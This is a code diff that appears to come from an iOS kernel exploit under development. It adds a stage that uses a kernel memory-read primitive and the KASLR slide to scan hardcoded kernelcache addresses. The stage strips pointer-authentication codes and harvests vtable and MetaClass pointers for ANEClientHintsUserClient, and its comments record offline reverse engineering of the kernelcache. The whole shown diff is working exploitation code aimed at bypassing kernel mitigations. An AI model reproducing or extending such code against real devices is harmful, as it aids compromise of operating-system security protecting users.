@@ -1905,6 +1905,58 @@ typedef struct {
         [self routeBCrumb:[NSString stringWithFormat:
             @"ROUTE-B %@ window chase %lu targets (%lu read-fails)", tag,
             (unsigned long)targets.count, (unsigned long)winFails]];
+        // beta96: THE REAL VTABLES. Kernelcache RE (offline, capstone):
+        //   - ctor @0x8d7dfcc builds ANEClientHintsUserClient's MetaClass
+        //     at gMetaClass 0xb7cc5e8 (name string @0x7453b4a confirmed)
+        //     and stores signed vtables 0x8024160 / 0x80247e0;
+        //   - the region 0x8024000+ holds fileoff-encoded code pointers
+        //     (0x041b7bb4 == fileoff of link 0xb1bbbb4 == beta93's hop
+        //     targets) plus the gMetaClass ref 0x47c85e8 -> vm 0xb7cc5e8;
+        //   - 0xb700200 is the runtime-filled MetaClass/vtable instance
+        //     region (all zeros in the file).
+        //   The task scan checked vtables 0x8024208/0x8023c18 -- WRONG
+        //   heads, which is why the 2-hop dive missed. Dump the runtime
+        //   state of all three regions and harvest TEXT_EXEC pointers.
+        {
+            uint64_t vtLo = self.slide + 0xfffffe0008024000ULL;
+            uint64_t vtHi = vtLo + 0x900;
+            NSUInteger vtHarvest = 0;
+            for (uint64_t a = vtLo; a < vtHi; a += 8) {
+                uint64_t w = 0;
+                if (![self routeBReadQword:a value:&w]) continue;
+                if (!w) continue;
+                [self emit:[NSString stringWithFormat:
+                    @"ROUTE-B %@ vtreg +%03zx=%@", tag,
+                    (size_t)(a - vtLo), KRWHex64(w)]];
+                uint64_t s = RouteBStripPAC(w);
+                if (s >= self.slide + 0xfffffe0008468000ULL &&
+                    s < self.slide + 0xfffffe000b39c000ULL) {
+                    vtHarvest += 1;
+                    if (vtHarvest <= 64)
+                        [self emit:[NSString stringWithFormat:
+                            @"ROUTE-B %@ VT head? +%03zx -> %@", tag,
+                            (size_t)(a - vtLo), KRWHex64(s)]];
+                }
+            }
+            // MetaClass instances: ANEClientHintsUserClient @0xb7cc5e8,
+            // ANEClientHints @0xb7cc5c0, instance region @0xb700200.
+            for (uint64_t g = 0; g < 3; g += 1) {
+                uint64_t mc = self.slide + (g == 0 ? 0xfffffe000b7cc5e8ULL :
+                                        g == 1 ? 0xfffffe000b7cc5c0ULL :
+                                                 0xfffffe000b700200ULL);
+                for (size_t off = 0; off < 0x40; off += 8) {
+                    uint64_t w = 0;
+                    [self routeBReadQword:mc + off value:&w];
+                    if (w)
+                        [self emit:[NSString stringWithFormat:
+                            @"ROUTE-B %@ meta[%lu] +0x%02zx=%@", tag, g, off,
+                            KRWHex64(w)]];
+                }
+            }
+            [self routeBCrumb:[NSString stringWithFormat:
+                @"ROUTE-B %@ vtreg done harvest=%lu", tag,
+                (unsigned long)vtHarvest]];
+        }
         // beta95: the bake-target records. win+0x1000.. holds 0x28-stride
         // records {heapObj(0xfe240c1b..), winSelf, metaPtr(0xfe1e40..),
         // counter, PAC(slotObj @0xfe0047ea..)}. The smeared slot (win+0x258)
